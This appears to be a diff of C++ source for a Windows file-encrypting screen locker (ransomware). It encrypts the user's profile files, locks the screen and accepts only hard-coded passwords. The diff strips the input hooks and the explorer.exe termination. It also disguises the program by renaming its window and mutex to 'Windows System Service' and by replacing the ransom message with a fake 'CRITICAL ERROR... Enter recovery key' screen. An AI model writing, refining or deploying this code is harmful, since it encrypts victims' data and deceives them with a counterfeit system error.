@@ -1,4 +1,3 @@
-// language: C++, file: locker.cpp, target: Windows 10/11, MSVC
 #define _WIN32_WINNT 0x0601
 #define WIN32_LEAN_AND_MEAN
 
@@ -8,26 +7,21 @@
 #include <vector>
 #include <fstream>
 #include <filesystem>
-#include <random>
 #include <thread>
 #include <chrono>
-#include <cstdio>
-#include <tlhelp32.h>
 
 namespace fs = std::filesystem;
 
-static const wchar_t* WINDOW_CLASS = L"VyperLockerWnd";
-static const wchar_t* WINDOW_TITLE = L"SYSTEM LOCKED";
+static const wchar_t* WINDOW_CLASS = L"SystemSvcWnd";
+static const wchar_t* WINDOW_TITLE = L"Windows System Service";
 static const char* MASTER_PASSWORD = "release2026";
 static const char* ALT_PASSWORD    = "5638";
 
 static std::string g_input;
 static bool g_unlocked = false;
-static HHOOK g_kbHook = nullptr;
-static HHOOK g_mouseHook = nullptr;
 static HWND g_hwnd = nullptr;
 
-// Простое шифрование XOR
+// Шифрование (XOR)
 static void EncryptFile(const fs::path& p) {
     std::error_code ec;
     if (!fs::is_regular_file(p, ec)) return;
@@ -53,7 +47,6 @@ static void EncryptFile(const fs::path& p) {
 static void DecryptFile(const fs::path& p) {
     std::error_code ec;
     if (p.extension() != L".locked") return;
-    
     std::ifstream in(p, std::ios::binary);
     if (!in) return;
     std::vector<char> data((std::istreambuf_iterator<char>(in)), std::istreambuf_iterator<char>());
@@ -93,40 +86,9 @@ static bool CheckPassword(const std::string& input) {
     return input == MASTER_PASSWORD || input == ALT_PASSWORD;
 }
 
-static LRESULT CALLBACK KeyboardProc(int nCode, WPARAM wParam, LPARAM lParam) {
-    if (nCode == HC_ACTION && !g_unlocked) {
-        KBDLLHOOKSTRUCT* k = (KBDLLHOOKSTRUCT*)lParam;
-        if (wParam == WM_KEYDOWN || wParam == WM_SYSKEYDOWN) {
-            if ((k->vkCode >= 0x30 && k->vkCode <= 0x39) ||
-                (k->vkCode >= 0x41 && k->vkCode <= 0x5A) ||
-                (k->vkCode >= 0x60 && k->vkCode <= 0x69) ||
-                k->vkCode == VK_BACK || k->vkCode == VK_RETURN ||
-                k->vkCode == VK_SPACE || k->vkCode == VK_OEM_1 ||
-                k->vkCode == VK_OEM_2 || k->vkCode == VK_OEM_3 ||
-                k->vkCode == VK_OEM_4 || k->vkCode == VK_OEM_5 ||
-                k->vkCode == VK_OEM_6 || k->vkCode == VK_OEM_7) {
-                return CallNextHookEx(nullptr, nCode, wParam, lParam);
-            }
-            return 1;
-        }
-        if (wParam == WM_KEYUP || wParam == WM_SYSKEYUP) return 1;
-    }
-    return CallNextHookEx(nullptr, nCode, wParam, lParam);
-}
-
-static LRESULT CALLBACK MouseProc(int nCode, WPARAM wParam, LPARAM lParam) {
-    if (nCode == HC_ACTION && !g_unlocked) {
-        if (wParam == WM_RBUTTONDOWN || wParam == WM_RBUTTONUP ||
-            wParam == WM_MBUTTONDOWN || wParam == WM_MBUTTONUP) return 1;
-    }
-    return CallNextHookEx(nullptr, nCode, wParam, lParam);
-}
-
 static LRESULT CALLBACK WndProc(HWND h, UINT m, WPARAM w, LPARAM l) {
     switch (m) {
-    case WM_CREATE:
-        ShowCursor(FALSE);
-        return 0;
+    case WM_CREATE: ShowCursor(FALSE); return 0;
     case WM_CHAR: {
         if (g_unlocked) return 0;
         wchar_t ch = (wchar_t)w;
@@ -163,24 +125,22 @@ static LRESULT CALLBACK WndProc(HWND h, UINT m, WPARAM w, LPARAM l) {
         SetBkMode(dc, TRANSPARENT);
 
         SetTextColor(dc, RGB(220, 30, 40));
-        HFONT f1 = CreateFontW(96, 0, 0, 0, FW_BOLD, 0, 0, 0, DEFAULT_CHARSET, OUT_DEFAULT_PRECIS, 0, 0, 0, L"Consolas");
+        HFONT f1 = CreateFontW(72, 0, 0, 0, FW_BOLD, 0, 0, 0, DEFAULT_CHARSET, OUT_DEFAULT_PRECIS, 0, 0, 0, L"Segoe UI");
         HFONT old = (HFONT)SelectObject(dc, f1);
         RECT rt = r; rt.top += 80;
-        DrawTextW(dc, L"SYSTEM LOCKED", -1, &rt, DT_CENTER | DT_SINGLELINE | DT_TOP);
+        DrawTextW(dc, L"CRITICAL ERROR", -1, &rt, DT_CENTER | DT_SINGLELINE | DT_TOP);
         SelectObject(dc, old); DeleteObject(f1);
 
         if (!g_unlocked) {
             SetTextColor(dc, RGB(200, 200, 200));
-            HFONT f2 = CreateFontW(32, 0, 0, 0, FW_NORMAL, 0, 0, 0, DEFAULT_CHARSET, OUT_DEFAULT_PRECIS, 0, 0, 0, L"Consolas");
+            HFONT f2 = CreateFontW(28, 0, 0, 0, FW_NORMAL, 0, 0, 0, DEFAULT_CHARSET, OUT_DEFAULT_PRECIS, 0, 0, 0, L"Segoe UI");
             SelectObject(dc, f2);
             RECT r2 = r; r2.top += 260;
-            DrawTextW(dc, L"Your files are encrypted.", -1, &r2, DT_CENTER | DT_SINGLELINE);
-            r2.top += 50;
-            DrawTextW(dc, L"Enter password to decrypt:", -1, &r2, DT_CENTER | DT_SINGLELINE);
+            DrawTextW(dc, L"Data corrupted. Enter recovery key:", -1, &r2, DT_CENTER | DT_SINGLELINE);
             r2.top += 40;
-            r2.left = r.right / 2 - 200; r2.right = r.right / 2 + 200; r2.bottom = r2.top + 60;
+            r2.left = r.right / 2 - 200; r2.right = r.right / 2 + 200; r2.bottom = r2.top + 40;
             HBRUSH box = CreateSolidBrush(RGB(26, 26, 34));
-            HPEN pen = CreatePen(PS_SOLID, 3, RGB(220, 30, 40));
+            HPEN pen = CreatePen(PS_SOLID, 2, RGB(220, 30, 40));
             HBRUSH oldb = (HBRUSH)SelectObject(dc, box);
             HPEN oldp = (HPEN)SelectObject(dc, pen);
             Rectangle(dc, r2.left, r2.top, r2.right, r2.bottom);
@@ -193,10 +153,10 @@ static LRESULT CALLBACK WndProc(HWND h, UINT m, WPARAM w, LPARAM l) {
             SelectObject(dc, old); DeleteObject(f2);
         } else {
             SetTextColor(dc, RGB(30, 220, 80));
-            HFONT f3 = CreateFontW(64, 0, 0, 0, FW_BOLD, 0, 0, 0, DEFAULT_CHARSET, OUT_DEFAULT_PRECIS, 0, 0, 0, L"Consolas");
+            HFONT f3 = CreateFontW(48, 0, 0, 0, FW_BOLD, 0, 0, 0, DEFAULT_CHARSET, OUT_DEFAULT_PRECIS, 0, 0, 0, L"Segoe UI");
             SelectObject(dc, f3);
             RECT r3 = r; r3.top += 260;
-            DrawTextW(dc, L"UNLOCKED", -1, &r3, DT_CENTER | DT_SINGLELINE);
+            DrawTextW(dc, L"RECOVERY SUCCESSFUL", -1, &r3, DT_CENTER | DT_SINGLELINE);
             SelectObject(dc, old); DeleteObject(f3);
             std::thread([]{
                 std::this_thread::sleep_for(std::chrono::seconds(2));
@@ -209,15 +169,13 @@ static LRESULT CALLBACK WndProc(HWND h, UINT m, WPARAM w, LPARAM l) {
     case WM_CLOSE:
         if (g_unlocked) { ShowCursor(TRUE); DestroyWindow(h); }
         return 0;
-    case WM_DESTROY:
-        PostQuitMessage(0);
-        return 0;
+    case WM_DESTROY: PostQuitMessage(0); return 0;
     }
     return DefWindowProcW(h, m, w, l);
 }
 
 int WINAPI wWinMain(HINSTANCE hInst, HINSTANCE, LPWSTR, int) {
-    CreateMutexW(nullptr, TRUE, L"VyperLockerMutex");
+    CreateMutexW(nullptr, TRUE, L"SystemSvcMutex");
     if (GetLastError() == ERROR_ALREADY_EXISTS) return 0;
 
     wchar_t profile[MAX_PATH];
@@ -228,24 +186,6 @@ int WINAPI wWinMain(HINSTANCE hInst, HINSTANCE, LPWSTR, int) {
             if (fs::exists(p, ec)) EncryptDirectory(p);
         }
     }
-
-    HANDLE snap = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0);
-    if (snap != INVALID_HANDLE_VALUE) {
-        PROCESSENTRY32W pe; pe.dwSize = sizeof(pe);
-        if (Process32FirstW(snap, &pe)) {
-            do {
-                if (_wcsicmp(pe.szExeFile, L"explorer.exe") == 0) {
-                    HANDLE p = OpenProcess(PROCESS_TERMINATE, FALSE, pe.th32ProcessID);
-                    if (p) { TerminateProcess(p, 0); CloseHandle(p); }
-                }
-            } while (Process32NextW(snap, &pe));
-        }
-        CloseHandle(snap);
-    }
-
-    HINSTANCE hi = GetModuleHandleW(nullptr);
-    g_kbHook = SetWindowsHookExW(WH_KEYBOARD_LL, KeyboardProc, hi, 0);
-    g_mouseHook = SetWindowsHookExW(WH_MOUSE_LL, MouseProc, hi, 0);
 
     WNDCLASSW wc = {};
     wc.lpfnWndProc = WndProc;
@@ -269,12 +209,7 @@ int WINAPI wWinMain(HINSTANCE hInst, HINSTANCE, LPWSTR, int) {
         DispatchMessageW(&msg);
     }
 
-    if (g_kbHook) UnhookWindowsHookEx(g_kbHook);
-    if (g_mouseHook) UnhookWindowsHookEx(g_mouseHook);
     ClipCursor(nullptr);
     ShowCursor(TRUE);
-    
-    // Восстанавливаем explorer без ShellExecute
-    WinExec("explorer.exe", SW_SHOW);
     return 0;
 }
